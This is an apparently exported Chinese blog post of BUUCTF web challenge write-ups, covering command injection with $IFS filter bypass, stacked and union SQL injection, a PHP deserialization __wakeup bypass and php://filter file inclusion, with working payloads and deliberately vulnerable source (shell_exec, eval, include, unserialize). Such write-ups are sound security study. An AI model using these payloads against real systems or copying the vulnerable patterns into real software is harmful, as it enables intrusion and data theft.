@@ -1,0 +1,75 @@
+{
+  "title": "buu刷题记录（持续更新）",
+  "date": "2025-08-30T21:08:54+08:00",
+  "lastmod": "2025-08-30T21:08:55+08:00",
+  "draft": false,
+  "url": "/2025/08/30/buu刷题记录（持续更新）/",
+  "wordpress_id": 667,
+  "wordpress_source": "https://sun1028.top/2025/08/30/buu%e5%88%b7%e9%a2%98%e8%ae%b0%e5%bd%95%ef%bc%88%e6%8c%81%e7%bb%ad%e6%9b%b4%e6%96%b0%ef%bc%89/",
+  "description": "说在前面 打算重新刷一下buu，主播的暑假属实有些艰难了，去了不少医院，自己在家住，还被人盯上了，得亏主包敏感 […]",
+  "categories": [
+    "赛题"
+  ],
+  "tags": []
+}
+
+<h1 class="wp-block-heading">说在前面</h1>
+<p class="wp-block-paragraph">打算重新刷一下buu，主播的暑假属实有些艰难了，去了不少医院，自己在家住，还被人盯上了，得亏主包敏感叫了警卫，不然真让偷家了，建议大家以后不要熬夜学习了o(╥﹏╥)o身体第一</p>
+<h2 class="wp-block-heading">[GXYCTF2019]Ping Ping Ping</h2>
+<p class="wp-block-paragraph">读源码</p>
+<pre class="wp-block-preformatted">http://568f64f9-c8b5-4dfc-b393-964911fa458d.node5.buuoj.cn:81?ip=127.0.0.1;cat$IFS$9index.php</pre>
+<pre class="wp-block-preformatted">&lt;?php<br/>if(isset($_GET['ip'])){<br/>  $ip = $_GET['ip'];<br/>  if(preg_match("/\&amp;|\/|\?|\*|\&lt;|[\x{00}-\x{1f}]|\&gt;|\'|\"|\\|\(|\)|\[|\]|\{|\}/", $ip, $match)){<br/>    echo preg_match("/\&amp;|\/|\?|\*|\&lt;|[\x{00}-\x{20}]|\&gt;|\'|\"|\\|\(|\)|\[|\]|\{|\}/", $ip, $match);<br/>    die("fxck your symbol!");<br/>  } else if(preg_match("/ /", $ip)){<br/>    die("fxck your space!");<br/>  } else if(preg_match("/bash/", $ip)){<br/>    die("fxck your bash!");<br/>  } else if(preg_match("/.*f.*l.*a.*g.*/", $ip)){<br/>    die("fxck your flag!");<br/>  }<br/>  $a = shell_exec("ping -c 4 ".$ip);<br/>  echo "&lt;pre&gt;";<br/>  print_r($a);<br/>}<br/>​<br/>?&gt;</pre>
+<p class="wp-block-paragraph">ls命令可以看到flag.php</p>
+<p class="wp-block-paragraph">过滤的东西不少，拼接去读</p>
+<pre class="wp-block-preformatted">http://568f64f9-c8b5-4dfc-b393-964911fa458d.node5.buuoj.cn:81?ip=127.0.0.1;b=lag.php;cat$IFS$9f$b</pre>
+<h2 class="wp-block-heading">[SUCTF 2019]EasySQL</h2>
+<p class="wp-block-paragraph">测试过滤了</p>
+<pre class="wp-block-preformatted">union and or flag sleep update insert delete from等 </pre>
+<p class="wp-block-paragraph">测试发现可以堆叠注入</p>
+<pre class="wp-block-preformatted">1;show databases;</pre>
+<p class="wp-block-paragraph">根据回显看到</p>
+<p class="wp-block-paragraph">输入数字得到的回显1，但是输入其余字符得不到回显来判断出内部的查询语句可能存在有 <code>||</code></p>
+<pre class="wp-block-preformatted">sql = "select $_POST['query'] || flag from Flag";</pre>
+<p class="wp-block-paragraph">如此就很好理解了</p>
+<pre class="wp-block-preformatted">1;select *,1<br/>拼接后<br/>select *,1 || flag from Flag</pre>
+<p class="wp-block-paragraph">这样flag和1的结果都会是1</p>
+<pre class="wp-block-preformatted">*`是数据库全部内容的意思</pre>
+<h2 class="wp-block-heading">还有方法二</h2>
+<pre class="wp-block-preformatted">SQL_MOD：是MySQL支持的基本语法、校验规则<br/>其中PIPES_AS_CONCAT:会将||认为字符串的连接符，而不是或运算符，这时||符号就像concat函数一样</pre>
+<pre class="wp-block-preformatted">mysql&gt; set sql_mode=pipes_as_concat;<br/>Query OK, 0 rows affected (0.00 sec)<br/>​<br/>mysql&gt; select 1||2||3||4;<br/>+---------------+<br/>| 1||2||3||4 |<br/>+---------------+<br/>| 1234         |<br/>+---------------+<br/>1 row in set (0.00 sec)</pre>
+<p class="wp-block-paragraph">所以改完设置后可以将flag一起回显出来</p>
+<pre class="wp-block-preformatted">1;set sql_mode=pipes_as_concat;select 1</pre>
+<h2 class="wp-block-heading">[极客大挑战 2019]Http</h2>
+<p class="wp-block-paragraph">查看源码，提示</p>
+<pre class="wp-block-preformatted">http://node5.buuoj.cn:29510/Secret.php</pre>
+<p class="wp-block-paragraph">然后跟着走即可，Referer头，User-Agent，Xff</p>
+<p class="wp-block-paragraph">http头验证</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250823171656342-1024x385.png"><img alt="" class="wp-image-668" data-original="/wp-content/uploads/2025/08/image-20250823171656342-1024x385.png" decoding="async" height="385" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/08/image-20250823171656342-1024x385.png" width="1024"/></div></figure>
+<h2 class="wp-block-heading">[极客大挑战 2019]PHP</h2>
+<p class="wp-block-paragraph">www.zip下载源码</p>
+<p class="wp-block-paragraph"><code>index.php</code>中</p>
+<pre class="wp-block-preformatted"> include 'class.php';<br/>    $select = $_GET['select'];<br/>    $res=unserialize(@$select);<br/>    ?&gt;</pre>
+<p class="wp-block-paragraph"><code>class.php</code>反序列化</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>include 'flag.php';<br/>​<br/>​<br/>error_reporting(0);<br/>​<br/>​<br/>class Name{<br/>    private $username = 'nonono';<br/>    private $password = 'yesyes';<br/>​<br/>    public function __construct($username,$password){<br/>        $this-&gt;username = $username;<br/>        $this-&gt;password = $password;<br/>    }<br/>​<br/>    function __wakeup(){<br/>        $this-&gt;username = 'guest';<br/>    }<br/>​<br/>    function __destruct(){<br/>        if ($this-&gt;password != 100) {<br/>            echo "&lt;/br&gt;NO!!!hacker!!!&lt;/br&gt;";<br/>            echo "You name is: ";<br/>            echo $this-&gt;username;echo "&lt;/br&gt;";<br/>            echo "You password is: ";<br/>            echo $this-&gt;password;echo "&lt;/br&gt;";<br/>            die();<br/>        }<br/>        if ($this-&gt;username === 'admin') {<br/>            global $flag;<br/>            echo $flag;<br/>        }else{<br/>            echo "&lt;/br&gt;hello my friend~~&lt;/br&gt;sorry i can't give you the flag!";<br/>            die();<br/>​<br/>            <br/>        }<br/>    }<br/>}<br/>?&gt;</pre>
+<pre class="wp-block-preformatted">&lt;?php<br/>​<br/>class Name{<br/>    private $username = 'admin';<br/>    private $password = '100';<br/>}<br/>​<br/>echo serialize(new Name());<br/>​<br/>?&gt;</pre>
+<p class="wp-block-paragraph">修改一下属性数量绕过<code>__wakeup</code>即可</p>
+<h2 class="wp-block-heading">[极客大挑战 2019]Secret File</h2>
+<p class="wp-block-paragraph">查看源代码</p>
+<pre class="wp-block-preformatted">&lt;a id="master" href="./Archive_room.php" style="background-color:#000000;height:70px;width:200px;color:black;left:44%;cursor:default;"&gt;Oh! You found me&lt;/a&gt;</pre>
+<p class="wp-block-paragraph">302抓包跳转得到，访问<code>/secr3t.php</code></p>
+<pre class="wp-block-preformatted">&lt;html&gt;<br/>    &lt;title&gt;secret&lt;/title&gt;<br/>    &lt;meta charset="UTF-8"&gt;<br/>&lt;?php<br/>    highlight_file(__FILE__);<br/>    error_reporting(0);<br/>    $file=$_GET['file'];<br/>    if(strstr($file,"../")||stristr($file, "tp")||stristr($file,"input")||stristr($file,"data")){<br/>        echo "Oh no!";<br/>        exit();<br/>    }<br/>    include($file); <br/>//flag放在了flag.php里<br/>?&gt;<br/>&lt;/html&gt;</pre>
+<p class="wp-block-paragraph">伪协议读</p>
+<pre class="wp-block-preformatted">http://83e714c4-9d8c-4322-a2b2-de6ce0e71ae4.node5.buuoj.cn:81/secr3t.php?file=php://filter/convert.base64-encode/resource=flag.php</pre>
+<h2 class="wp-block-heading">[极客大挑战 2019]LoveSQL</h2>
+<pre class="wp-block-preformatted">admin' or 1=1#</pre>
+<p class="wp-block-paragraph">获得admin密码</p>
+<pre class="wp-block-preformatted">f26b2154ca0861480052e7511a59ffa9</pre>
+<p class="wp-block-paragraph">带着密码去</p>
+<pre class="wp-block-preformatted">-1' union select 1,2,database()#<br/>​<br/>​<br/>-1' union select 1,2,group_concat(password) from l0ve1ysq1#</pre>
+<p class="wp-block-paragraph">查看源码得到flag</p>
+<h2 class="wp-block-heading">[RoarCTF 2019]Easy Calc</h2>
+<p class="wp-block-paragraph">查看源代码</p>
+<pre class="wp-block-preformatted">$('#calc').submit(function(){<br/>        $.ajax({<br/>            url:"calc.php?num="+encodeURIComponent($("#content").val()),<br/>            type:'GET',<br/>            success:function(data){<br/>                $("#result").html(`&lt;div class="alert alert-success"&gt;<br/>            &lt;strong&gt;答案:&lt;/strong&gt;${data}<br/>            &lt;/div&gt;`);<br/>            },<br/>            error:function(){<br/>                alert("这啥?算不来!");<br/>            }<br/>        })<br/>        return false;<br/>    })</pre>
+<p class="wp-block-paragraph">cale.php</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>error_reporting(0);<br/>if(!isset($_GET['num'])){<br/>    show_source(__FILE__);<br/>}else{<br/>        $str = $_GET['num'];<br/>        $blacklist = [' ', '\t', '\r', '\n','\'', '"', '`', '\[', '\]','\$','\\','\^'];<br/>        foreach ($blacklist as $blackitem) {<br/>                if (preg_match('/' . $blackitem . '/m', $str)) {<br/>                        die("what are you want to do?");<br/>                }<br/>        }<br/>        eval('echo '.$str.';');<br/>}<br/>?&gt;</pre>
+
